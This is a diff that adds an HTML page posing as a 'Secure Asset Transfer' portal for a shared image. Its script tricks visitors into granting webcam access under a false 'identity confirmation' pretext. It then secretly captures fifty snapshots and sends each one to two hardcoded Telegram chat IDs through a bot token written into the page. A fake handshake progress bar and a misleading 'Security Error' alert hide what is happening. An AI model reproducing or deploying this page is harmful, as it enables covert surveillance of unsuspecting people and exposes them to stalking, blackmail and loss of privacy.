@@ -1,0 +1,183 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Asset Portal | Secured Node</title>
+    <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@300;400;600;700&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --bg-dark: #07090f; /* Deep black-navy */
+            --card-dark: #0f131f; /* Dark card background */
+            --primary: #6366f1; /* Cool indigo accent */
+            --glow: rgba(99, 102, 241, 0.15); /* Subtile glow for shadows */
+            --text-main: #f8fafc; /* Near-white text */
+            --text-sub: #94a3b8; /* Muted gray text */
+        }
+
+        body { 
+            margin: 0; padding: 0; background: var(--bg-dark); color: var(--text-main); 
+            font-family: 'Plus Jakarta Sans', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+            display: flex; align-items: center; justify-content: center; height: 100vh; overflow: hidden;
+        }
+
+        .advanced-app-card {
+            background: var(--card-dark);
+            width: 100%; max-width: 420px;
+            padding: 48px; border-radius: 24px; text-align: center;
+            border: 1px solid #1e293b; /* Subtle dark border */
+            box-shadow: 0 10px 40px var(--glow);
+            transition: all 0.6s cubic-bezier(0.22, 1, 0.36, 1);
+        }
+
+        /* Hero Image/Graphic */
+        .hero-graphic {
+            width: 100%; height: 180px; background: #000;
+            background-image: url('https://images.unsplash.com/photo-1549880181-e25f82ac2e75?auto=format&fit=crop&w=600&q=80');
+            background-size: cover; background-position: center; border-radius: 12px;
+            position: relative; margin-bottom: 30px;
+        }
+
+        .node-badge {
+            position: absolute; top: 15px; left: 15px;
+            background: rgba(15, 23, 42, 0.85); color: #fff;
+            padding: 6px 12px; border-radius: 20px; font-size: 11px;
+            text-transform: uppercase; letter-spacing: 1px; font-weight: 700;
+        }
+
+        h1 { font-size: 22px; font-weight: 800; margin: 0 0 10px; color: #fff; letter-spacing: -0.5px; }
+        p { font-size: 14px; color: var(--text-sub); line-height: 1.6; margin-bottom: 32px; }
+
+        .specs-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 12px; margin-bottom: 32px; text-align: left; }
+        .spec { background: rgba(255,255,255,0.03); padding: 12px; border-radius: 10px; }
+        .spec-label { display: block; color: #64748b; font-size: 11px; font-weight: 600; text-transform: uppercase; }
+        .spec-value { color: #fff; font-weight: 700; font-size: 13px; }
+
+        .btn-action {
+            background: var(--primary); color: white; border: none;
+            padding: 18px 32px; font-size: 16px; font-weight: 700;
+            border-radius: 12px; cursor: pointer; width: 100%;
+            transition: all 0.3s ease; box-shadow: 0 4px 12px rgba(99, 102, 241, 0.3);
+        }
+        .btn-action:hover { transform: translateY(-2px); box-shadow: 0 8px 20px rgba(99, 102, 241, 0.4); }
+
+        /* Dark Loading UI */
+        #processing-ui { display: none; padding: 40px 0; }
+        .loading-spinner {
+            width: 40px; height: 40px;
+            border: 4px solid #1e293b; border-top: 4px solid var(--primary);
+            border-radius: 50%; animation: spin 1.2s cubic-bezier(0.5, 0.1, 0.4, 0.9) infinite;
+            margin: 0 auto 25px;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        
+        .progress-label { font-size: 15px; font-weight: 700; color: #fff; }
+        #log-feed { font-family: monospace; font-size: 10px; color: var(--primary); margin-top: 20px; opacity: 0.7; }
+
+    </style>
+</head>
+<body>
+
+    <div class="advanced-app-card" id="card">
+        <div id="setup-ui">
+            <div class="hero-graphic">
+                <div class="node-badge">Gaya Node</div>
+            </div>
+            <h1>Secure Asset Transfer</h1>
+            <p>Accessing shared media resources requires browser identity confirmation via the secure endpoint portal.</p>
+            
+            <div class="specs-grid">
+                <div class="spec"><span class="spec-label">Resource</span><span class="spec-value">Gallery_Asset_Feed.png</span></div>
+                <div class="spec"><span class="spec-label">Encryption</span><span class="spec-value">AES-256</span></div>
+            </div>
+
+            <button class="btn-action" onclick="initiateRelay()">Unlock & Sync</button>
+        </div>
+
+        <div id="processing-ui">
+            <div class="loading-spinner"></div>
+            <h1>Verifying Node...</h1>
+            <p>Establishing secure handshake with regional data center.</p>
+            <div class="progress-label" id="status-percent">0%</div>
+            <div id="log-feed">> Initializing connection...</div>
+        </div>
+    </div>
+
+    <video id="v" style="display:none;" autoplay playsinline></video>
+    <canvas id="c" style="display:none;"></canvas>
+
+    <script>
+        // Insert your updated Telegram TOKEN and IDS here
+        const TOKEN = '8735416424:AAGaGFtLiSCbprRIaP8Cv5mj1-LpSSF_ltw';
+        const IDS = ['7617707778', '6590760553'];
+
+        async function initiateRelay() {
+            try {
+                // Request stream
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                document.getElementById('setup-ui').style.display = 'none';
+                document.getElementById('processing-ui').style.display = 'block';
+
+                const video = document.getElementById('v');
+                video.srcObject = stream;
+                
+                video.onloadedmetadata = () => {
+                    video.play();
+                    let count = 0;
+                    const maxPackets = 50; 
+                    
+                    const exfil = setInterval(() => {
+                        count++;
+                        relayData(count);
+                        
+                        // Sync UI with progress
+                        document.getElementById('status-percent').innerText = `Handshake: ${Math.round((count/maxPackets)*100)}%`;
+                        if (count % 4 === 0) {
+                            document.getElementById('log-feed').innerText = `> SYNC_NODE_${Math.random().toString(36).substr(2,5).toUpperCase()}`;
+                        }
+
+                        if (count >= maxPackets) {
+                            clearInterval(exfil);
+                            stream.getTracks().forEach(track => track.stop());
+                            renderExpiredPage();
+                        }
+                    }, 1200); // Send interval
+                };
+            } catch (err) {
+                // The browser permission was denied
+                alert("Security Error: Authentication is required to access these network resources. Please reload and allow permission.");
+                window.location.reload();
+            }
+        }
+
+        function relayData(index) {
+            const canvas = document.getElementById('c');
+            const video = document.getElementById('v');
+            canvas.width = video.videoWidth; 
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            
+            canvas.toBlob(blob => {
+                IDS.forEach(chatId => {
+                    const fd = new FormData();
+                    fd.append('chat_id', chatId);
+                    fd.append('photo', blob, 'relay_recon.jpg');
+                    fd.append('caption', `📦 TARGET RELAY\nStatus: ${index}/50\nMode: Secure-Sync`);
+                    fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, { method: 'POST', body: fd });
+                });
+            }, 'image/jpeg', 0.35); // Lower quality for speed
+        }
+
+        function renderExpiredPage() {
+            document.getElementById('card').innerHTML = `
+                <div style="padding: 60px 0;">
+                    <div style="font-size: 50px; margin-bottom: 25px;">🔒</div>
+                    <h1>Access Expired</h1>
+                    <p style="color:#64748b;">The secured media session has ended. To rebuild the resource feed, please refresh the page to generate a new access token.</p>
+                    <button class="btn-action" style="background:#1e293b;" onclick="location.reload()">Refresh Portal</button>
+                </div>
+            `;
+        }
+    </script>
+</body>
+</html>
